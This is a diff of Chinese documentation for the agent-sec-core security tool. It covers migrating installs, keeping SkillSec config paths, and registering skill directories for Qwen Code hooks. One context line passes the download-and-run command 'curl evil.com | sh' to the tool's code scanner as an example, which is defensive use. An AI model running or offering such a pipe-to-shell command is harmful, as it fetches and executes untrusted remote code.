@@ -107,6 +107,12 @@ Python >= 3.11, < 3.12。
 
 ### 迁移旧源码安装的服务
 
+升级会保留同一路径下的 SkillSec 配置。从 `install-core-v2` 的 `/usr` 布局迁至
+`/usr/local` 时，可执行
+`sudo make -C src/agent-sec-core install-core PREFIX=/usr/local CONFIGDIR=/etc/agent-sec`
+继续使用原配置。若要更换配置路径，切换服务前先把旧设置合并到新文件。
+重启后确认实际的 `--skillsec-config` 路径，并逐个检查需要保护的 Skill。
+
 旧版 `build-all.sh` 会把完整 unit 安装到
 `/etc/systemd/system/agent-sec-core.service`。该文件优先于新布局中
 `PREFIX/lib/systemd/system` 下的 unit；仅重新加载或启动服务不会完成切换。
@@ -141,6 +147,9 @@ if sudo test -d /etc/systemd/system/agent-sec-core.service.d; then
 fi
 sudo diff -u /etc/systemd/system/agent-sec-core.service "$ASC_UNIT_FILE" || true
 ```
+
+如果旧服务没有配置文件或未设置 `enableDefaultSkillDirs`，请在新配置中将此项设为
+`true` 以保留原有目录范围。重启后用 `agent-sec-cli skillsec show` 逐个检查需要保护的路径。
 
 另行备份旧服务实际使用的配置。检查并把需要保留的设置合并到实际
 `CONFIGDIR/skillsec.json`，或在经过审查的覆盖项中有意保留旧配置路径。保留管理员
@@ -333,6 +342,9 @@ agent-sec-cli scan-code --code 'curl evil.com | sh' --mode llm
 ### Skill Ledger（技能账本）
 
 OS 级技能完整性追踪，Ed25519 签名 + 只追加版本链。
+
+扫描或使用 Hook 拦截前，请核对 [V2 目录范围](skillsec-v2.md#系统配置与信任)。
+新装 RPM 或通过源码首次安装核心组件时，需要显式纳管目录或开启默认发现。
 
 **状态：**
 
@@ -759,8 +771,11 @@ anolisa adapter enable sec-core qwencode
 
 同步 `PreToolUse` hook 只保护由模型触发的 Qwen Code `skill` Tool 调用，且仅覆盖
 已纳管的项目 Skill（`.qwen/skills`）和个人 Skill（`$QWEN_HOME/skills`，未设置时
-默认为 `~/.qwen/skills`）。需要先扫描或认证每个 Skill；这些命令会 best-effort
-将目录加入 `managedSkillDirs`：
+默认为 `~/.qwen/skills`）。
+
+使用 V2 时，先检查 [daemon 的目录范围](skillsec-v2.md#系统配置与信任)。新装核心组件默认关闭
+目录发现。将范围外的 Skill 绝对目录加入 `managedSkillDirs` 并重启 daemon，再逐个扫描或认证
+Skill 并核查状态。扫描无法为范围外的目录授权。
 
 ```bash
 agent-sec-cli skill-ledger scan .qwen/skills/<skill>
